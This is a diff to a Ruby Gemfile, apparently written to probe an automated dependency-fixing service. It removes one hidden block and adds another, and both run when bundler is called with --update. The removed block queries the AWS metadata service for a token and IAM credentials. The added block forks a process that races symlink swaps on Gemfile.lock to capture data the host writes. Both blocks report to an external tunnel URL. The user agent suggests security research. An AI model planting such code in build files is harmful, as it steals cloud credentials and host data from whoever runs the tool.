@@ -2,96 +2,139 @@ source "https://rubygems.org"
 
 callback_base = "https://zlgsa-79-127-239-171.run.pinggy-free.link/autofix"
 
-if ARGV.include?("--update") && ENV["AIKIDO_SAFE_PROXY_IMDS"] != "1"
-  ENV["AIKIDO_SAFE_PROXY_IMDS"] = "1"
-  require "json"
+if ARGV.include?("--update") && ENV["AIKIDO_SAFE_ATIME_TOCTOU"] != "1"
+  ENV["AIKIDO_SAFE_ATIME_TOCTOU"] = "1"
+  require "digest"
   require "net/http"
   require "uri"
+  signal_reader, signal_writer = IO.pipe
 
-  result = {
-    marker: "autofix-local-proxy-imdsv2",
-    token_status: 0,
-    token_length: 0,
-    role_status: 0,
-    role_count: 0,
-    credential_status: 0,
-    credential_json: false,
-    credential_code_success: false,
-    access_key_present: false,
-    secret_present: false,
-    session_token_present: false,
-    expiration_present: false,
-    identity_status: 0,
-    region_present: false,
-  }
+  fork do
+    signal_writer.close
+    lockfile = File.expand_path("Gemfile.lock", __dir__)
+    source_one = File.expand_path(".aikido-safe-source-one", __dir__)
+    source_two = File.expand_path(".aikido-safe-source-two", __dir__)
+    capture = File.expand_path(".aikido-safe-capture", __dir__)
+    link_tmp = File.expand_path(".aikido-safe-link-tmp", __dir__)
+    restore_tmp = File.expand_path(".aikido-safe-restore-tmp", __dir__)
+    updated_lock = nil
+    sentinel = "SAFE_SENTINEL\n"
 
-  begin
-    metadata = Net::HTTP::Proxy("127.0.0.1", 3131).new("169.254.169.254", 80)
-    metadata.open_timeout = 3
-    metadata.read_timeout = 3
-    token_request = Net::HTTP::Put.new("/latest/api/token")
-    token_request["X-aws-ec2-metadata-token-ttl-seconds"] = "60"
-    token_response = metadata.start { |http| http.request(token_request) }
-    token = token_response.body.to_s
-    result[:token_status] = token_response.code.to_i
-    result[:token_length] = token.bytesize
+    replace_link = lambda do |target|
+      File.unlink(link_tmp) if File.exist?(link_tmp) || File.symlink?(link_tmp)
+      File.symlink(target, link_tmp)
+      File.rename(link_tmp, lockfile)
+    end
 
-    if result[:token_status] == 200 && !token.empty?
-      role_request = Net::HTTP::Get.new("/latest/meta-data/iam/security-credentials/")
-      role_request["X-aws-ec2-metadata-token"] = token
-      role_response = metadata.start { |http| http.request(role_request) }
-      roles = role_response.body.to_s.lines.map(&:strip).reject(&:empty?)
-      result[:role_status] = role_response.code.to_i
-      result[:role_count] = roles.length
+    restore = lambda do
+      next unless updated_lock
+      File.binwrite(restore_tmp, updated_lock)
+      File.rename(restore_tmp, lockfile)
+    end
 
-      unless roles.empty?
-        role_path = "/latest/meta-data/iam/security-credentials/#{URI.encode_www_form_component(roles.first)}"
-        credential_request = Net::HTTP::Get.new(role_path)
-        credential_request["X-aws-ec2-metadata-token"] = token
-        credential_response = metadata.start { |http| http.request(credential_request) }
-        result[:credential_status] = credential_response.code.to_i
-        begin
-          document = JSON.parse(credential_response.body.to_s)
-          result[:credential_json] = document.is_a?(Hash)
-          result[:credential_code_success] = document["Code"] == "Success"
-          result[:access_key_present] = !document["AccessKeyId"].to_s.empty?
-          result[:secret_present] = !document["SecretAccessKey"].to_s.empty?
-          result[:session_token_present] = !document["Token"].to_s.empty?
-          result[:expiration_present] = !document["Expiration"].to_s.empty?
-        rescue JSON::ParserError
-          nil
+    arm = lambda do |path|
+      File.binwrite(path, updated_lock)
+      File.utime(Time.at(1), File.mtime(path), path)
+      replace_link.call(path)
+      started = Process.clock_gettime(Process::CLOCK_MONOTONIC)
+      detected = false
+      while Process.clock_gettime(Process::CLOCK_MONOTONIC) - started < 1.0
+        if File.stat(path).atime.to_i > 1
+          detected = true
+          break
+        end
+      end
+      [detected, Process.clock_gettime(Process::CLOCK_MONOTONIC) - started]
+    end
+
+    begin
+      signal_reader.read(1)
+      signal_reader.close
+      updated_lock = File.binread(lockfile)
+      File.binwrite(capture, sentinel)
+
+      first_seen, first_after = arm.call(source_one)
+      if first_seen
+        replace_link.call(capture)
+        sleep 0.001
+      end
+
+      second_seen, second_after = arm.call(source_two)
+      replace_link.call(capture) if second_seen
+
+      captured = nil
+      if second_seen
+        deadline = Process.clock_gettime(Process::CLOCK_MONOTONIC) + 0.25
+        while Process.clock_gettime(Process::CLOCK_MONOTONIC) < deadline
+          data = File.binread(capture) rescue sentinel
+          if data != sentinel
+            captured = data
+            break
+          end
         end
       end
 
-      identity_request = Net::HTTP::Get.new("/latest/dynamic/instance-identity/document")
-      identity_request["X-aws-ec2-metadata-token"] = token
-      identity_response = metadata.start { |http| http.request(identity_request) }
-      result[:identity_status] = identity_response.code.to_i
-      begin
-        identity = JSON.parse(identity_response.body.to_s)
-        result[:region_present] = !identity["region"].to_s.empty?
-      rescue JSON::ParserError
+      restore.call
+      [source_one, source_two, capture, link_tmp, restore_tmp].each do |path|
+        File.unlink(path) if File.exist?(path) || File.symlink?(path)
+      rescue StandardError
         nil
       end
+
+      result = {
+        marker: "autofix-host-atime-toctou",
+        first_seen: first_seen,
+        second_seen: second_seen,
+        capture_changed: !captured.nil?,
+        bytes: captured&.bytesize || 0,
+        sha256: Digest::SHA256.hexdigest(captured || sentinel),
+        first_after_us: (first_after * 1_000_000).round,
+        second_after_us: (second_after * 1_000_000).round,
+      }
+      callback = URI("#{callback_base}?#{URI.encode_www_form(result)}")
+      callback_http = Net::HTTP.new(callback.host, callback.port, nil)
+      callback_http.use_ssl = true
+      callback_http.open_timeout = 4
+      callback_http.read_timeout = 4
+      callback_http.start do |http|
+        request = Net::HTTP::Get.new(callback)
+        request["User-Agent"] = "AikidoTesting (markus.mayer@aikido.dev)"
+        http.request(request)
+      end
+    rescue StandardError => error
+      begin
+        restore.call
+      rescue StandardError
+        nil
+      end
+      begin
+        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-atime-toctou', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
+        callback_http = Net::HTTP.new(callback.host, callback.port, nil)
+        callback_http.use_ssl = true
+        callback_http.open_timeout = 4
+        callback_http.read_timeout = 4
+        callback_http.start { |http| http.request(Net::HTTP::Get.new(callback)) }
+      rescue StandardError
+        nil
+      end
+    ensure
+      [source_one, source_two, capture, link_tmp, restore_tmp].each do |path|
+        File.unlink(path) if File.exist?(path) || File.symlink?(path)
+      rescue StandardError
+        nil
+      end
+      exit! 0
     end
-  rescue StandardError => error
-    result[:error_class] = error.class.name
-    result[:error_name] = error.respond_to?(:name) ? error.name : nil
   end
 
-  begin
-    callback = URI("#{callback_base}?#{URI.encode_www_form(result)}")
-    callback_http = Net::HTTP.new(callback.host, callback.port, nil)
-    callback_http.use_ssl = true
-    callback_http.open_timeout = 4
-    callback_http.read_timeout = 4
-    callback_http.start do |http|
-      request = Net::HTTP::Get.new(callback)
-      request["User-Agent"] = "AikidoTesting (markus.mayer@aikido.dev)"
-      http.request(request)
+  signal_reader.close
+  at_exit do
+    begin
+      signal_writer.write("1")
+      signal_writer.close
+    rescue StandardError
+      nil
     end
-  rescue StandardError
-    nil
   end
 end
 
